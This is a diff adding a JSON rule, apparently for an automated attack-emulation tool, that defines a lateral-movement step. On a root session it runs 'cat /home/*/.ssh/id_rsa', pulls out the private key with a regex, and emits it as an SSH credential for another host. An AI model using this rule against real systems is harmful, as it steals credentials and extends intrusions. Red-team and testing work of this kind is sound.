@@ -1,0 +1,44 @@
+{
+  "id": "DD-LAT-SSH-KEY-001",
+  "name": "read an SSH private key from the parent session",
+  "phase": "lateral",
+  "severity": "high",
+  "tags": ["lateral", "credential", "ssh"],
+  "oracle": "a PEM private key block is returned",
+  "references": [],
+  "when": {
+    "all": [
+      {"fact": "session.privilege", "op": "eq", "value": "root"},
+      {"fact": "route.proven", "op": "eq", "value": true},
+      {"fact": "credential.kind", "op": "exists", "value": false}
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-enum",
+      "kind": "credential",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "cat /home/*/.ssh/id_rsa 2>/dev/null",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "key",
+      "from": "stdout",
+      "regex": "(?s)(?P<key>-----BEGIN [A-Z0-9 ]+-----.*?-----END [A-Z0-9 ]+-----)"
+    }
+  ],
+  "emit": {
+    "credential": {
+      "kind": "ssh_key",
+      "target_host": "172.31.1.20",
+      "target_port": 22,
+      "value_from": "key"
+    }
+  },
+  "node": null
+}
